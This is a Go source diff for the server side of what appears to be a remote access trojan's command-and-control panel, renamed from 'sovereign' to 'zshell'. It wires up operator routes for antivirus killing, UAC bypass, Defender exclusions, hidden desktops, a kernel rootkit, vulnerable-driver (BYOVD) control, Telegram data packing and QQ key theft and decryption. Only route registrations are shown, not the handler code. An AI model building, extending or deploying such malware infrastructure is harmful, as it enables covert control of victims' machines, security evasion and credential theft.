@@ -2,8 +2,8 @@ package server
 
 import (
 	"github.com/gin-gonic/gin"
-	"github.com/r0si/sovereign/internal/db"
-	"github.com/r0si/sovereign/internal/server/middleware"
+	"github.com/r0si/zshell/internal/db"
+	"github.com/r0si/zshell/internal/server/middleware"
 )
 
 func (s *Server) registerAgentRoutes(auth *gin.RouterGroup) {
@@ -26,6 +26,8 @@ func (s *Server) registerAgentRoutes(auth *gin.RouterGroup) {
 		agentsRead.GET("/api/agents", s.handleListAgents)
 		agentsRead.GET("/api/agents/unlinked", s.handleListUnlinkedAgents)
 		agentsRead.GET("/api/agents/:id/screenshots", s.handleListAgentScreenshots)
+		// Screen wall aggregate first-load read: latest frame per visible beacon.
+		agentsRead.GET("/api/screens/latest", s.handleScreensLatest)
 		agentsRead.GET("/api/agents/:id/timeline", s.handleAgentTimeline)
 		agentsRead.GET("/agents/:id/token/list", s.handleGetTokens)
 		agentsRead.GET("/api/agents/:id/processes", s.handleGetProcesses)
@@ -151,6 +153,32 @@ func (s *Server) registerAgentCommandRoutes(auth *gin.RouterGroup) {
 		agentCmd.POST("/uninstall", s.handleUninstall)
 		agentCmd.POST("/set_sleep", s.handleSetSleep)
 		agentCmd.POST("/keep_awake", s.handleKeepAwake)
+		// System administration (optional "sysadmin" agent module).
+		agentCmd.POST("/service_manage", s.handleSysadminServiceManage)
+		agentCmd.POST("/proxy", s.handleSysadminProxy)
+		agentCmd.POST("/hosts", s.handleSysadminHosts)
+		agentCmd.POST("/power", s.handleSysadminPower)
+		agentCmd.POST("/reg_list", s.handleSysadminRegList)
+		agentCmd.POST("/remote_message", s.handleSysadminRemoteMessage)
+		// P2: two-way chat, screen recording, hidden desktop, browser automation.
+		agentCmd.POST("/remote_chat", s.handleP2RemoteChat)
+		agentCmd.POST("/screen_record", s.handleP2ScreenRecord)
+		agentCmd.POST("/hidden_desktop", s.handleP2HiddenDesktop)
+		agentCmd.POST("/browser_automation", s.handleP2BrowserAutomation)
+		// P3: system depth and client data.
+		agentCmd.POST("/fast_search", s.handleP3FastSearch)
+		agentCmd.POST("/defender_exclude", s.handleP3DefenderExclude)
+		agentCmd.POST("/credential_purge", s.handleP3CredentialPurge)
+		agentCmd.POST("/telegram_pack", s.handleP3TelegramPack)
+		agentCmd.POST("/qq_key", s.handleP3QQKey)
+		agentCmd.POST("/qq_decrypt", s.handleP3QQDecrypt)
+		// P4: BYOVD control plane, kernel rootkit plugin, resident plugin host.
+		agentCmd.POST("/driver_ioctl", s.handleP4DriverIoctl)
+		agentCmd.POST("/driver_unload", s.handleP4DriverUnload)
+		agentCmd.POST("/rootkit", s.handleP4Rootkit)
+		agentCmd.POST("/module", s.handleP4Module)
+		// P5: bounded stress testing.
+		agentCmd.POST("/stress_test", s.handleP5StressTest)
 		agentCmd.POST("/kill_av", s.handleKillAV)
 		agentCmd.POST("/elevate", s.handleElevate)
 		agentCmd.POST("/uac_bypass", s.handleUACBypass)
@@ -252,6 +280,8 @@ func (s *Server) registerAgentCommandRoutes(auth *gin.RouterGroup) {
 		filesRead.GET("/transfers/:transfer_id", s.handleGetTransfer)
 		filesRead.GET("/transfers/:transfer_id/file", s.handleGetTransferFile)
 		filesRead.POST("/transfers/:transfer_id/resume", s.handleResumeTransfer)
+		filesRead.GET("/uploads", s.handleListAgentUploads)
+		filesRead.GET("/uploads/:filename", s.handleServeUpload)
 	}
 
 	filesWrite := auth.Group("/agents/:id")
